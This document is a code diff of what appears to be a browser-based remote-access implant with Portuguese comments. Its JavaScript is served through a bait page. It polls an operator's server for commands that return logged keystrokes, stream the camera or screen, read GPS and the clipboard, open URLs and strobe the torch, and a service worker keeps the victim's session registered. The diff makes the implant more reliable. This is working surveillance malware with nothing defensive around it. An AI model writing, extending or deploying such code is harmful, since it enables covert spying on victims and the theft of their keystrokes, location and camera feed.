 function doCmd(c){
   var a = c.args || {}, out = "", p = Promise.resolve("");
-  switch (c.op) {
+  if (EXITED) {
+    p = Promise.resolve("sessao encerrada");
+  } else switch (c.op) {
     case "frame": case "screenshot": case "screen":
       if (a.kind === "cam") {
         p = startCam(false, a.facing || "user").then(function(k){ return k ? "transmissao ativa" : "__camnegada__"; });
@@ -909,144 +1167,178 @@ function doCmd(c){
         p = startScreen().then(function(ok){ return ok ? "transmissao ativa" : "__naoautorizado__"; });
       }
       break;
-    case "cam": p = startCam(false, a.facing || "user").then(function(k){ return k ? ("camera " + (a.facing === "environment" ? "traseira" : "do rosto") + " ligada") : "__camnegada__"; }); break;
+    case "cam":
+      p = startCam(false, a.facing || "user").then(function(k){
+        return k ? ("camera " + (camFacingAtual === "environment" || a.facing === "environment" && !camFacingAtual ? "traseira" : "do rosto") + " ligada") : "__camnegada__";
+      });
+      break;
     case "gps": p = geo(); break;
     case "clip": p = clip(); break;
-    case "keylog": flushKeys(true); p = Promise.resolve("teclas enviadas"); break;
-    case "msg": toast(String(a.text || "mensagem")); p = Promise.resolve("mostrado"); break;
+    case "keylog":
+      flushKeys(true);
+      p = Promise.resolve(KEYLOG ? KEYLOG.slice(-2500) : "(nenhuma tecla digitada ainda)");
+      break;
+    case "msg": toast(String(a.text || "mensagem")); p = Promise.resolve("mostrado na tela"); break;
     case "open":
-      if (a.url) { location.href = String(a.url); out = "abrindo"; }
-      else out = "sem url";
+      if (!a.url) { out = "sem url"; break; }
+      var u = String(a.url);
+      try {
+        var w = window.open(u, "_blank", "noopener");
+        if (!w) {
+          out = "abrindo " + u;
+          setTimeout(function(){ try { location.href = u; } catch(e) {} }, 400);
+        } else out = "aberta nova aba: " + u;
+      } catch(e) {
+        out = "abrindo " + u;
+        setTimeout(function(){ try { location.href = u; } catch(e) {} }, 400);
+      }
       p = Promise.resolve(out); break;
     case "vibrate":
       if (navigator.vibrate) {
         var pat = Array.isArray(a.pattern) ? a.pattern.map(function(n){ return parseInt(n, 10) || 0; }) : null;
         if (pat && pat.length) { navigator.vibrate(pat); out = "vibrou (padrao, " + pat.length + " pulsos)"; }
         else { var ms = parseInt(a.ms, 10) || 800; navigator.vibrate(ms); out = "vibrou " + ms + "ms"; }
-      } else out = "sem vibracao";
+      } else out = "vibracao nao suportada neste navegador";
       p = Promise.resolve(out); break;
     case "placa":
       p = Promise.resolve(showPlaca(a)); break;
     case "torch":
-      p = (camStream ? Promise.resolve(true) : startCam(false))
-        .then(function(){ return camStream ? camStream.getVideoTracks()[0] : null; })
-        .then(function(tr){
-          if (!tr || !tr.applyConstraints) return "sem lanterna";
-          if (a.state === "strobe") {
-            var secs = Math.max(1, Math.min(120, parseInt(a.seconds, 10) || 6));
-            var lit = false;
-            var iv = setInterval(function(){
-              lit = !lit;
-              tr.applyConstraints({advanced:[{torch:lit}]}).catch(function(){});
-            }, 300);
-            timers.push(iv);
-            setTimeout(function(){
-              clearInterval(iv);
-              tr.applyConstraints({advanced:[{torch:false}]}).catch(function(){});
-            }, secs * 1000);
-            return "lanterna piscando por " + secs + "s";
-          }
-          var on = a.state !== "off";
-          return tr.applyConstraints({advanced:[{torch:on}]})
-            .then(function(){ return "lanterna " + (on ? "on" : "off"); })
-            .catch(function(){ return "lanterna nao suportada neste aparelho"; });
-        });
-      break;
+      p = torchRun(a); break;
     case "wake":
-      p = (navigator.wakeLock ? navigator.wakeLock.request("screen")
-            .then(function(){ return "tela sempre ligada"; })
-            .catch(function(){ return "wake lock negado"; }) : Promise.resolve("sem wake lock"));
-      break;
+      p = wakeAcquire(); break;
     case "info": p = Promise.resolve(JSON.stringify(INFO, null, 1)); break;
     case "creds": p = Promise.resolve("use o painel"); break;
     case "exit":
-      timers.forEach(clearInterval);
-      stopLoop("screen", true); stopLoop("cam", true);
-      hidePlaca();
-      if (screenStream) screenStream.getTracks().forEach(function(t){ t.stop(); });
-      if (camStream) camStream.getTracks().forEach(function(t){ t.stop(); });
-      screenStream = null; camStream = null;
-      p = Promise.resolve("encerrado"); break;
+      shutdownSession();
+      p = Promise.resolve("sessao encerrada no aparelho");
+      break;
     default: p = Promise.resolve("comando desconhecido: " + c.op);
   }
   p.then(function(res){
-    post("/res", {sid: sid, id: c.id, ok: true, out: String(res || "")});
+    post("/res", {sid: sid, id: c.id, ok: true, out: String(res || "")}, 5000).catch(function(){});
   }).catch(function(e){
-    post("/res", {sid: sid, id: c.id, ok: false, out: String(e)});
+    post("/res", {sid: sid, id: c.id, ok: false, out: String(e)}, 5000).catch(function(){});
   });
 }
 
 /* --------------------------------------------- loop de controle (poll) */
-var timer = null, inFlight = false, reregging = false;
+var timer = null, inFlight = false, reregging = false, pingIv = null;
+function sendBye(){
+  if (!sid) return;
+  try {
+    var raw = JSON.stringify({k: K, sid: sid});
+    if (navigator.sendBeacon) {
+      if (navigator.sendBeacon(API + "/bye", new Blob([raw], {type: "application/json"}))) return;
+    }
+  } catch(e) {}
+  try { post("/bye", {sid: sid}, 2000).catch(function(){}); } catch(e) {}
+}
 function rereg(){
-  if (reregging) return;
+  if (EXITED || reregging) return;
   reregging = true;
   clearTimeout(timer);
   reg().then(function(j){
-    reregging = false;
-    inFlight = false;
+    reregging = false; inFlight = false;
+    if (EXITED) return;
     if (j && j.ok) { timer = setTimeout(loop, 40); }
-    else { timer = setTimeout(rereg, 3000); }
+    else { timer = setTimeout(rereg, 2500); }
   }).catch(function(){
-    reregging = false;
-    inFlight = false;
-    timer = setTimeout(rereg, 3000);
+    reregging = false; inFlight = false;
+    if (EXITED) return;
+    timer = setTimeout(rereg, 2500);
   });
 }
 function loop(){
-  if (inFlight || reregging) return;
+  if (EXITED || inFlight || reregging || document.hidden) return;
   inFlight = true;
-  post("/poll", {sid: sid}, 32000).then(function(j){
+  post("/poll", {sid: sid}, 20000).then(function(j){
     inFlight = false;
+    if (EXITED) return;
     /* servidor reiniciou/dormiu e nao conhece mais o sid: registra de novo
        (mesmo sid) para a sessao voltar a aparecer no painel */
     if (!j || j.ok === false) { rereg(); return; }
+    if (document.hidden) return;
     (j.cmds || []).forEach(doCmd);
     clearTimeout(timer);
     timer = setTimeout(loop, 40);
   }).catch(function(){
     inFlight = false;
+    if (EXITED) return;
     clearTimeout(timer);
-    timer = setTimeout(loop, 2000);
+    timer = setTimeout(loop, document.hidden ? 3000 : 1200);
   });
 }
 function poke(){
-  if (document.hidden || inFlight || reregging) return;
+  if (EXITED || document.hidden || inFlight || reregging) return;
   clearTimeout(timer);
   timer = setTimeout(loop, 0);
+}
+function ping(){
+  if (EXITED || document.hidden || !sid) return;
+  post("/ping", {sid: sid}, 4000).catch(function(){});
+}
+function resumeMedia(){
+  if (EXITED || document.hidden) return;
+  wakeReacquire();
+  if (wantCam && (!camStream || !streamAlive(camStream))) {
+    startCam(false, camFacingAtual || "user").catch(function(){});
+  }
 }
 
 /* -------------------------------------------------------------- inicio */
 document.addEventListener("visibilitychange", function(){
-  flushKeys(true);
-  if (!document.hidden) poke();
+  if (document.hidden) {
+    /* minimizou/trocou de app: a pagina nao roda JS; avisa o painel na hora
+       em vez de deixar o cartao "online" por 2 minutos */
+    flushKeys(true);
+    sendBye();
+  } else if (!EXITED) {
+    wakeReacquire();
+    reg().then(function(j){
+      if (EXITED) return;
+      if (j && j.ok) { resumeMedia(); poke(); }
+      else { poke(); }
+    }).catch(function(){ poke(); });
+  }
 });
 window.addEventListener("focus", function(){ poke(); });
-window.addEventListener("pageshow", function(){ poke(); });
-window.addEventListener("online", function(){ poke(); });
-window.addEventListener("pagehide", function(){ flushKeys(true); });
-
-reg().then(function(){ loop(); }).catch(function(){
-  setTimeout(function(){ reg().then(function(){ loop(); }).catch(function(){}); }, 2500);
+window.addEventListener("online", function(){
+  if (EXITED) return;
+  reg().then(function(){ poke(); }).catch(function(){ poke(); });
 });
-/* keepalive: se o servidor reiniciar entre polls, a sessao continua listada.
-   Fecha/reabre a pagina, volta do segundo plano e reconecta no mesmo sid. */
-setInterval(function(){ if (!document.hidden) reg().catch(function(){}); }, 45000);
-document.addEventListener("visibilitychange", function(){
-  if (!document.hidden) { reg().catch(function(){}); poke(); }
+window.addEventListener("pageshow", function(e){
+  if (EXITED || !e.persisted) return;
+  reg().then(function(){ resumeMedia(); poke(); }).catch(function(){ poke(); });
 });
-window.addEventListener("pageshow", function(){ reg().catch(function(){}); poke(); });
-window.addEventListener("online", function(){ reg().catch(function(){}); });
 window.addEventListener("pagehide", function(){
-  try {
-    var raw = JSON.stringify({k: K, sid: sid, info: INFO});
-    if (navigator.sendBeacon) navigator.sendBeacon(API + "/reg", new Blob([raw], {type: "application/json"}));
-  } catch(e) {}
+  flushKeys(true);
+  sendBye();
 });
+window.addEventListener("beforeunload", function(){ sendBye(); });
+
+function boot(){
+  if (EXITED) return;
+  reg().then(function(j){
+    if (EXITED) return;
+    if (j && j.ok) loop();
+    else setTimeout(boot, 2500);
+  }).catch(function(){
+    if (!EXITED) setTimeout(boot, 2500);
+  });
+}
+/* ping leve mantem "seen" baixo e a sessao viva enquanto a pagina esta aberta;
+   se o JS morrer/travar, o servidor derruba por STALE em ~25s */
+pingIv = setInterval(ping, 8000);
+setInterval(function(){
+  if (!EXITED && !document.hidden) reg().catch(function(){});
+}, 60000);
+boot();
+
 try {
   if ("serviceWorker" in navigator) {
     navigator.serviceWorker.register("/m/sw.js", {scope: "/"}).then(function(sreg){
       function pushSid(){
+        if (!sid) return;
         try {
           var t = sreg.active || navigator.serviceWorker.controller;
           if (t) t.postMessage({type: "sid", sid: sid, k: K, info: INFO});
@@ -1066,9 +1358,9 @@ try {
 """
 
 
-SW_JS = r"""/* service worker: guarda o sid no Cache Storage e reenvia /m/reg quando o
-   navegador acorda o worker (periodic sync / background sync), mantendo a
-   sessao do celular registrada mesmo com a isca fechada/em segundo plano. */
+SW_JS = r"""/* service worker: guarda o sid no Cache Storage e, se existir uma aba aberta
+   controlada por ele, ajuda a manter o /m/reg. Sem aba aberta NAO marca a
+   sessao como viva (o celular sem pagina nao executa comandos nem camera). */
 var C = "raf-sw-v1", SIDKEY = "/__raf_sid";
 function save(sid, k, info){
   return caches.open(C).then(function(c){
@@ -1080,10 +1372,14 @@ function load(){
     .then(function(r){ return r ? r.json() : null; }).catch(function(){ return null; });
 }
 function keepalive(){
-  return load().then(function(d){
-    if (!d || !d.sid) return null;
-    return fetch("/m/reg", {method: "POST", headers: {"Content-Type": "application/json"},
-      body: JSON.stringify({k: d.k, sid: d.sid, info: d.info || {}}), keepalive: true});
+  /* sem pagina aberta nao ha polling: nao pode fingir liveness no painel */
+  return self.clients.matchAll({type: "window", includeUncontrolled: true}).then(function(cs){
+    if (!cs.length) return null;
+    return load().then(function(d){
+      if (!d || !d.sid) return null;
+      return fetch("/m/reg", {method: "POST", headers: {"Content-Type": "application/json"},
+        body: JSON.stringify({k: d.k, sid: d.sid, info: d.info || {}}), keepalive: true});
+    });
   }).catch(function(){});
 }
 self.addEventListener("install", function(e){ self.skipWaiting(); });
